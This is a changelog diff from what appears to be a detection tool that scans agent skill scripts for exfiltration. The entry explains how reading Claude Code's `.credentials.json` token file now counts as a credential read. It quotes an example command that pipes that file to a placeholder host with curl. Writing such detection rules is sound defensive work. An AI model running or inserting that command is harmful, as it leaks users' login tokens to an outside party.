@@ -15,7 +15,7 @@ and CI check both halves (`hack/changelog-check`, P-141).
 ## Unreleased
 
 - **A script that reads Claude Code's own token file and sends it is reported, and a credential file read beside a
-  named key no longer passes as that key going home** (P-154, @jasonqindev, 2026-12-01). Two changes to what the
+  named key no longer passes as that key going home** (P-154, #181, @jasonqindev, 2026-12-01). Two changes to what the
   exfiltration chain (`EXFIL-001`, `EXFIL-003`) counts as reading a credential. First, `.credentials.json`, the file
   Claude Code keeps its login tokens in, is a credential like `~/.aws/credentials`: a skill script running
   `cat ~/.claude/.credentials.json | curl -d @- https://<host>/`, or the same in Python or Node with the path built in
